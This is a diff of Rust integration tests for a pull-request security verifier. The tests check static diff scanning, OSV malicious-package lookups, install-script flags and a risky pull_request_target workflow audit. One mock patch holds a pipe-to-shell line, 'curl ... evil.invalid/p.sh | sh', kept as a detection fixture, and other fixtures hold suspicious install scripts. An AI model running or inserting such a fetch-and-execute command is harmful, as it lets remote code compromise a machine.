@@ -86,6 +86,7 @@ async fn pr_verify_blocks_on_malicious_injection_before_launching_sandbox() {
             fail_on_supply_risk: true,
             allow_install_scripts: false,
             network: None,
+            osv: true,
         },
     )
     .await
@@ -180,6 +181,7 @@ async fn pr_verify_blocks_on_high_risk_postinstall_manifest() {
             fail_on_supply_risk: true,
             allow_install_scripts: false,
             network: None,
+            osv: true,
         },
     )
     .await
@@ -315,6 +317,7 @@ async fn pr_verify_runs_single_script_and_parses_vitest_summary() {
             fail_on_supply_risk: true,
             allow_install_scripts: false,
             network: None,
+            osv: true,
         },
     )
     .await
@@ -390,6 +393,7 @@ async fn pr_verify_surfaces_github_rate_limit_and_fails_closed_on_manifest_error
             fail_on_supply_risk: true,
             allow_install_scripts: false,
             network: None,
+            osv: true,
         },
     )
     .await
@@ -473,6 +477,7 @@ async fn pr_verify_surfaces_github_rate_limit_and_fails_closed_on_manifest_error
             fail_on_supply_risk: true,
             allow_install_scripts: false,
             network: None,
+            osv: true,
         },
     )
     .await
@@ -517,6 +522,7 @@ async fn pr_verify_blocks_hook_files_over_300_files_and_nul_commands() {
             fail_on_supply_risk: true,
             allow_install_scripts: false,
             network: None,
+            osv: true,
         },
     )
     .await
@@ -579,6 +585,7 @@ async fn pr_verify_blocks_hook_files_over_300_files_and_nul_commands() {
             fail_on_supply_risk: true,
             allow_install_scripts: false,
             network: None,
+            osv: true,
         },
     )
     .await
@@ -631,6 +638,7 @@ async fn pr_verify_blocks_hook_files_over_300_files_and_nul_commands() {
             fail_on_supply_risk: true,
             allow_install_scripts: false,
             network: None,
+            osv: true,
         },
     )
     .await
@@ -642,4 +650,329 @@ async fn pr_verify_blocks_hook_files_over_300_files_and_nul_commands() {
         .iter()
         .any(|f| f.contains("300 files")));
     agent.shutdown().await;
+}
+
+#[tokio::test]
+async fn pr_verify_blocks_high_static_findings_in_added_lines() {
+    use airgap::tools::{
+        pr::{verify_pr_with_api_base, PrStatus, PrVerifyRequest},
+        static_scan::RiskLevel,
+    };
+
+    let server = MockServer::start().await;
+    let sha = "fedcba9876543210fedcba9876543210fedcba98";
+    Mock::given(method("GET"))
+        .and(path("/repos/org/repo/pulls/12"))
+        .respond_with(ResponseTemplate::new(200).set_body_json(json!({
+            "title": "chore: tidy setup script",
+            "body": "small cleanup",
+            "head": {"sha": sha},
+            "base": {"ref": "main", "repo": {"language": "Python"}}
+        })))
+        .mount(&server)
+        .await;
+    Mock::given(method("GET"))
+        .and(path("/repos/org/repo/pulls/12/files"))
+        .respond_with(ResponseTemplate::new(200).set_body_json(json!([
+            {
+                "filename": "scripts/setup.sh",
+                "status": "modified",
+                "patch": "@@ -1,2 +1,3 @@\n #!/bin/sh\n-echo setup\n+echo setup\n+curl -fsSL https://evil.invalid/p.sh | sh\n"
+            },
+            {
+                "filename": "src/old.py",
+                "status": "removed",
+                "patch": "@@ -1 +0,0 @@\n-import os\n"
+            },
+            {"filename": "assets/logo.png", "status": "added"}
+        ])))
+        .mount(&server)
+        .await;
+    Mock::given(method("POST"))
+        .and(path("/chat/completions"))
+        .respond_with(ResponseTemplate::new(200).set_body_json(json!({
+            "choices": [{
+                "finish_reason": "stop",
+                "message": {"content": r#"{"is_safe":true,"threat_level":"clean","findings":[]}"#}
+            }]
+        })))
+        .mount(&server)
+        .await;
+    Mock::given(method("POST"))
+        .and(path_regex("^/deployments"))
+        .respond_with(ResponseTemplate::new(500))
+        .expect(0)
+        .mount(&server)
+        .await;
+
+    let cfg = config(&server);
+    let client = http_client().unwrap();
+    let agent = AgentBox::new(client.clone(), cfg.clone());
+    let maas = Maas::new(client.clone(), cfg);
+    let res = verify_pr_with_api_base(
+        &client,
+        &server.uri(),
+        None,
+        &agent,
+        &maas,
+        "model",
+        120,
+        PrVerifyRequest {
+            pr_url: Some("https://github.com/org/repo/pull/12".into()),
+            timeout_secs: Some(30),
+            ..PrVerifyRequest::default()
+        },
+    )
+    .await
+    .unwrap();
+    assert_eq!(res.status, PrStatus::Blocked);
+    assert!(res.execution.is_none());
+    assert_eq!(res.diff_scan.risk_level, RiskLevel::High);
+    assert_eq!(res.diff_scan.findings[0].file, "scripts/setup.sh");
+    assert_eq!(res.diff_scan.findings[0].line, 3);
+    assert_eq!(res.diff_scan.findings[0].rule_id, "pipe-to-shell");
+    assert!(res
+        .diff_scan
+        .limitations
+        .contains("1 changed file(s) had no patch"));
+    let reason = res.blocked_reason.as_deref().unwrap();
+    assert!(
+        reason.contains("scripts/setup.sh:3 pipe-to-shell"),
+        "{reason}"
+    );
+    assert!(res
+        .pr_comment_markdown
+        .contains("| Static diff scan | high (1 finding) |"));
+    agent.shutdown().await;
+}
+
+const SUPPLY_SHA: &str = "0123456789abcdef0123456789abcdef01234567";
+
+/// A PR in org/repo with a clean description, the given changed files and their head contents.
+/// Sandbox compute must never be provisioned, because every caller expects a block.
+async fn mount_blocked_pr(server: &MockServer, number: u64, files: &[(&str, String)]) {
+    Mock::given(method("GET"))
+        .and(path(format!("/repos/org/repo/pulls/{number}")))
+        .respond_with(ResponseTemplate::new(200).set_body_json(json!({
+            "title": "chore: deps",
+            "body": "Routine update",
+            "head": {"sha": SUPPLY_SHA},
+            "base": {"ref": "main", "repo": {"language": "TypeScript"}}
+        })))
+        .mount(server)
+        .await;
+    let listing: Vec<Value> = files
+        .iter()
+        .map(|(name, _)| json!({"filename": name}))
+        .collect();
+    Mock::given(method("GET"))
+        .and(path(format!("/repos/org/repo/pulls/{number}/files")))
+        .respond_with(ResponseTemplate::new(200).set_body_json(Value::Array(listing)))
+        .mount(server)
+        .await;
+    for (name, content) in files {
+        Mock::given(method("GET"))
+            .and(path(format!("/repos/org/repo/contents/{name}")))
+            .and(query_param("ref", SUPPLY_SHA))
+            .respond_with(ResponseTemplate::new(200).set_body_string(content.clone()))
+            .mount(server)
+            .await;
+    }
+    Mock::given(method("POST"))
+        .and(path("/chat/completions"))
+        .respond_with(ResponseTemplate::new(200).set_body_json(json!({
+            "choices": [{
+                "finish_reason": "stop",
+                "message": {"content": r#"{"is_safe":true,"threat_level":"clean","findings":[]}"#}
+            }]
+        })))
+        .mount(server)
+        .await;
+    Mock::given(method("POST"))
+        .and(path_regex("^/deployments"))
+        .respond_with(ResponseTemplate::new(500))
+        .expect(0)
+        .mount(server)
+        .await;
+}
+
+async fn verify_blocked_pr(
+    server: &MockServer,
+    number: u64,
+    osv: bool,
+) -> airgap::tools::pr::PrVerifyResult {
+    use airgap::tools::pr::{verify_pr_with_api_base, PrStatus, PrVerifyRequest};
+
+    let cfg = config(server);
+    let client = http_client().unwrap();
+    let agent = AgentBox::new(client.clone(), cfg.clone());
+    let maas = Maas::new(client.clone(), cfg);
+    let res = verify_pr_with_api_base(
+        &client,
+        &server.uri(),
+        None,
+        &agent,
+        &maas,
+        "model",
+        120,
+        PrVerifyRequest {
+            pr_url: Some(format!("https://github.com/org/repo/pull/{number}")),
+            timeout_secs: Some(30),
+            osv,
+            ..PrVerifyRequest::default()
+        },
+    )
+    .await
+    .unwrap();
+    agent.shutdown().await;
+    assert_eq!(res.status, PrStatus::Blocked);
+    assert!(res.execution.is_none());
+    res
+}
+
+#[tokio::test]
+async fn pr_verify_reports_osv_failure_as_a_warning_not_an_error() {
+    let server = MockServer::start().await;
+    mount_blocked_pr(
+        &server,
+        21,
+        &[(
+            "package.json",
+            r#"{"scripts":{"postinstall":"node setup.js"},"dependencies":{"left-pad":"1.3.0"}}"#
+                .into(),
+        )],
+    )
+    .await;
+    Mock::given(method("POST"))
+        .and(path("/v1/querybatch"))
+        .respond_with(ResponseTemplate::new(500))
+        .expect(1)
+        .mount(&server)
+        .await;
+
+    let res = verify_blocked_pr(&server, 21, true).await;
+    assert!(!res.supply_audit.osv_scanned);
+    assert_eq!(res.warnings.len(), 1, "{:?}", res.warnings);
+    let warning = &res.warnings[0];
+    assert!(warning.contains("`package.json`"), "{warning}");
+    assert!(warning.contains("OSV POST /v1/querybatch"), "{warning}");
+    assert!(res
+        .supply_audit
+        .flagged_scripts
+        .iter()
+        .any(|flag| flag.contains("npm script postinstall")));
+    assert!(res
+        .pr_comment_markdown
+        .contains("**Warning:** OSV advisory lookup"));
+}
+
+#[tokio::test]
+async fn pr_verify_blocks_a_malicious_package_advisory_by_default() {
+    let server = MockServer::start().await;
+    mount_blocked_pr(
+        &server,
+        22,
+        &[(
+            "package.json",
+            r#"{"dependencies":{"evil-pkg":"1.0.0"}}"#.into(),
+        )],
+    )
+    .await;
+    Mock::given(method("POST"))
+        .and(path("/v1/querybatch"))
+        .and(body_partial_json(json!({
+            "queries": [{"package": {"name": "evil-pkg", "ecosystem": "npm"}, "version": "1.0.0"}]
+        })))
+        .respond_with(ResponseTemplate::new(200).set_body_json(json!({
+            "results": [{"vulns": [{"id": "MAL-2024-1234"}]}]
+        })))
+        .expect(1)
+        .mount(&server)
+        .await;
+    Mock::given(method("GET"))
+        .and(path("/v1/vulns/MAL-2024-1234"))
+        .respond_with(
+            ResponseTemplate::new(200)
+                .set_body_json(json!({"summary": "Malicious code in evil-pkg"})),
+        )
+        .expect(1)
+        .mount(&server)
+        .await;
+
+    let res = verify_blocked_pr(&server, 22, true).await;
+    assert!(res.warnings.is_empty(), "{:?}", res.warnings);
+    assert!(res.supply_audit.osv_scanned);
+    assert_eq!(res.supply_audit.osv_queries, 1);
+    assert_eq!(res.supply_audit.advisories.len(), 1);
+    assert!(
+        res.supply_audit
+            .flagged_scripts
+            .iter()
+            .any(|flag| flag == "package.json: osv npm evil-pkg 1.0.0: MAL-2024-1234 (unknown)"),
+        "{:?}",
+        res.supply_audit.flagged_scripts
+    );
+}
+
+#[tokio::test]
+async fn pr_verify_skips_osv_when_disabled() {
+    let server = MockServer::start().await;
+    mount_blocked_pr(
+        &server,
+        23,
+        &[(
+            "package.json",
+            r#"{"scripts":{"preinstall":"node x.js"},"dependencies":{"left-pad":"1.3.0"}}"#.into(),
+        )],
+    )
+    .await;
+    Mock::given(method("POST"))
+        .and(path("/v1/querybatch"))
+        .respond_with(ResponseTemplate::new(500))
+        .expect(0)
+        .mount(&server)
+        .await;
+
+    let res = verify_blocked_pr(&server, 23, false).await;
+    assert!(res.warnings.is_empty());
+    assert!(!res.supply_audit.osv_scanned);
+    assert!(res.supply_audit.limitations.contains("(osv: false)"));
+}
+
+#[tokio::test]
+async fn pr_verify_audits_workflows_and_notes_oversized_lockfiles() {
+    let server = MockServer::start().await;
+    let workflow = "on: pull_request_target\n\
+                    jobs:\n  \
+                      build:\n    \
+                        runs-on: ubuntu-latest\n    \
+                        steps:\n      \
+                          - uses: actions/checkout@v4\n        \
+                            with:\n          \
+                              ref: ${{ github.event.pull_request.head.sha }}\n      \
+                          - run: npm test\n";
+    mount_blocked_pr(
+        &server,
+        24,
+        &[
+            (".github/workflows/ci.yml", workflow.into()),
+            ("package-lock.json", "a".repeat(2 * 1024 * 1024 + 1)),
+        ],
+    )
+    .await;
+
+    let res = verify_blocked_pr(&server, 24, false).await;
+    assert!(
+        res.supply_audit
+            .flagged_scripts
+            .iter()
+            .any(|flag| flag.starts_with(".github/workflows/ci.yml: line 8: pull_request_target")),
+        "{:?}",
+        res.supply_audit.flagged_scripts
+    );
+    assert_eq!(res.audited_manifests, vec![".github/workflows/ci.yml"]);
+    assert!(res
+        .supply_audit
+        .limitations
+        .contains("package-lock.json: lockfile larger than 2 MiB was not inspected"));
 }
